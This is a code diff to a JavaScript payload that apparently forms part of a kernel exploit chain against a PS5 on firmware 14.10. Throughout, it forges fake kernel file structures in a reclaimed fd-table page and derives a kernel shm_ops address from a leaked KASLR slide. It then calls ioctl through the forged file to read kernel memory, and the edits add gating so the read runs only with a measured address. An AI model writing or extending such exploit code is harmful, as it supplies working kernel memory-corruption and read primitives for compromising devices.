@@ -19,8 +19,12 @@
 // adapted for the bench harness model (rop.bench-ext.js, boot.bench-ext.js).
 // SESSION_2026-12-14 sections 7, 8, 9; ps5-d1-design-mapa-rounds-2026-12-19.md.
 //
-// CRASH_CLASS: MODERATE -- mprotect(COW) + ftruncate(0) may crash if the stale PTE is not
-// handled; the GPU submit may crash if 14.10 differs from 14.00. No kernel write.
+// CRASH_CLASS: HIGH -- mprotect(COW) + ftruncate(0) may crash if the stale PTE is not handled,
+// the GPU submit may crash if 14.10 differs from 14.00, and the round-17 ioctl dispatches
+// through the forged file's f_ops (kern_ioctl -> fp->f_ops->fo_ioctl): a wrong f_ops is an
+// indirect CALL through a bad kernel table = panic, not a read. The ioctl is therefore gated on
+// a MEASURED 14.10 shm_ops (round 16/17); without it the probe runs the reclaim + F_GETFL scan
+// only and withholds the ioctl. No kernel write.
 //
 // usage: install as payload.js in the galberik tree, serve from the bench host.
 //        dry-run: node tools/tests/test_p924_fd_table_reclaim_logic.js
@@ -274,15 +278,24 @@ function p924_run() {
   if (R === 16) {
     if (K.stop) return [err()];
     // The slide comes from p901's AF_ROUTE leak (measured before this probe runs).
-    // For now, read it from the R1 submit result or accept 0 (the probe still runs;
-    // the read addresses will be wrong if slide is 0, but nothing crashes).
     if (!K.slide) K.slide = 0n;
-    K.shmOps = BigInt(K.SHM_OPS_RVA) + 0xffffffff80000000n + K.slide;
+    // f_ops is CALLED by the kernel: kern_ioctl -> fp->f_ops->fo_ioctl(...). A wrong f_ops is an
+    // indirect call through a bad kernel table = panic, NOT a read that returns -1. The 14.00
+    // shm_ops RVA is not a 14.10 address (record sec 7.3/7.4), so the round-17 ioctl is withheld
+    // unless a MEASURED 14.10 shm_ops was injected as globalThis.P924_SHM_OPS_14_10 (from the
+    // GPU-DMA bootstrap read, p926). Planting f_ops here and running the F_GETFL scan is still
+    // safe: F_GETFL reads f_flag through fget/fdrop and never dispatches through f_ops, and
+    // f_count is held at 0x10 so fdrop never reaches fo_close.
+    K.measuredShmOps = (typeof globalThis.P924_SHM_OPS_14_10 === 'bigint') ? globalThis.P924_SHM_OPS_14_10 : null;
+    K.shmOps = (K.measuredShmOps !== null)
+      ? K.measuredShmOps
+      : (BigInt(K.SHM_OPS_RVA) + 0xffffffff80000000n + K.slide);
     // Build the source page with 4 fake struct files at FAKE_OFF[0..3].
     // Each slot's f_data points to a different target so the first read discovers
     // the kernel layout. Slot 0: read shm_ops table itself (f_data = shmOps - SHM_READ_OFF).
-    // Slot 1: spare (f_data = 0, reads whatever is at kernel address 0 + 0xbc = crash guard:
-    //         the ioctl returns -1 if f_data is unmapped, it doesn't crash).
+    // Slot 1: spare (f_data = 0). NOTE: a null/unmapped f_DATA may make the handler return -1,
+    //         but that is only reached once f_OPS is a correct shm_ops and shm_ioctl runs; a
+    //         wrong f_ops panics in the dispatch before f_data is ever read. "spare" != "safe".
     // Slot 2: spare. Slot 3: spare.
     const targets = [
       K.shmOps - BigInt(K.SHM_READ_OFF),   // slot 0: reads the first u32 of shm_ops
@@ -353,14 +366,22 @@ function p924_run() {
       '|candFds=' + K.candFds.length);
 
     const calls = [];
-    if (K.hitFd >= 0) {
-      // We found a forged fd. The slot tells us which fake file it points to.
-      // Read via ioctl: the handler reads u32 at f_data + 0xbc and copies it to userland.
+    if (K.hitFd >= 0 && K.measuredShmOps !== null) {
+      // A forged fd landed AND a measured 14.10 shm_ops was injected, so fo_ioctl is the real
+      // shm_ioctl and the ioctl is a kernel READ (u32 at f_data + 0xbc), not a blind call.
       K.readOut = malloc(16);
       K.readOut2 = malloc(16);
-      // Slot 0 reads the first u32 of shm_ops (f_data = shmOps - 0xbc, so read = shmOps + 0).
-      // This should be the address of shm_read or shm_mmap or similar.
       calls.push(sc(K.IOCTL, [K.hitFd, K.SHM_IOCTL_CMD, K.readOut], 'kread0'));
+      calls.push(sc(K.FCNTL, [K.hitFd, K.F_GETFL, 0], 'gfAfter'));
+      calls.push(err());
+    } else if (K.hitFd >= 0) {
+      // Reclaim confirmed, but the ioctl is WITHHELD: with no measured 14.10 shm_ops the forged
+      // f_ops is a 14.00 address, and the ioctl would be an indirect call through it (panic).
+      // Measure shm_ops first with the GPU-DMA bootstrap read (p926) and inject it as
+      // globalThis.P924_SHM_OPS_14_10. The F_GETFL re-read below is safe (no f_ops dispatch).
+      beacon('P924_BLOCKED', 'reclaim landed hitFd=' + K.hitFd + ' slot=' + K.hitSlot +
+        '|ioctl withheld: no measured 14.10 shm_ops (f_ops would be called through the 14.00 table = panic)' +
+        '|next=p926 GPU-DMA bootstrap read');
       calls.push(sc(K.FCNTL, [K.hitFd, K.F_GETFL, 0], 'gfAfter'));
       calls.push(err());
     } else {
